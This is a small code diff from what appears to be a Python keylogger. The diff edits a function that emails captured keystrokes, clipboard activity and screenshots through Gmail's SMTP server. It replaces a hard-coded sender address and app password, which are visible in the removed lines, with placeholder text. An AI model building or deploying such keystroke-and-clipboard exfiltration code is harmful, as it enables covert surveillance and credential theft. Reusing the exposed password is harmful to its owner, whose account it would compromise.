@@ -29,9 +29,9 @@ def sendEmail(message):
 def sendEmailWithAttachment(keystroke_message, clipboard_message, screenshot_path=None):
     smtp_server = "smtp.gmail.com"
     port = 587
-    sender_email = "jainam.18201@sakec.ac.in"
-    password = "forh yeht ckcn tssx"
-    receiver_email = "jainam.18201@sakec.ac.in"
+    sender_email = "Sender Email"
+    password = "which you will get from sender app passwords"
+    receiver_email = "receiver email"
 
     msg = MIMEMultipart()
     msg['From'] = sender_email
@@ -79,3 +79,4 @@ CLIPBOARD ACTIVITY:
         if server is not None:
 
             server.quit()
+
